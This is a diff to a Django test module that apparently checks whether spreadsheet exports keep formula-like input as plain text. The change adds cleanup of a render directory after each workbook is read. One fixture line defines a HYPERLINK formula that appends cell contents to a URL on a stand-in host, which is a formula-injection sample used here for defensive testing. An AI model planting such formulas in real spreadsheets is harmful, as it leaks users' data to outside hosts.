@@ -9,6 +9,7 @@ check that the exports contain them as plain, unchanged text.
 import datetime
 
 import openpyxl
+from contrib.media import discard_render
 from contrib.media import ensure_media_dir
 from contrib.media import media_path
 from django.test import TestCase
@@ -28,8 +29,14 @@ FORMULA = '=HYPERLINK("https://e.example/?"&A3&B3,"Details")'
 
 
 def cells(filename):
-    """Map every non-empty cell of the active sheet to its ``(value, data_type)``."""
-    sheet = openpyxl.load_workbook(media_path(filename)).active
+    """Map every non-empty cell of the active sheet to its ``(value, data_type)``.
+
+    The render directory is removed afterwards, as serving the file would.
+    """
+    try:
+        sheet = openpyxl.load_workbook(media_path(filename)).active
+    finally:
+        discard_render(filename)
     return {
         cell.coordinate: (cell.value, cell.data_type)
         for row in sheet.iter_rows()
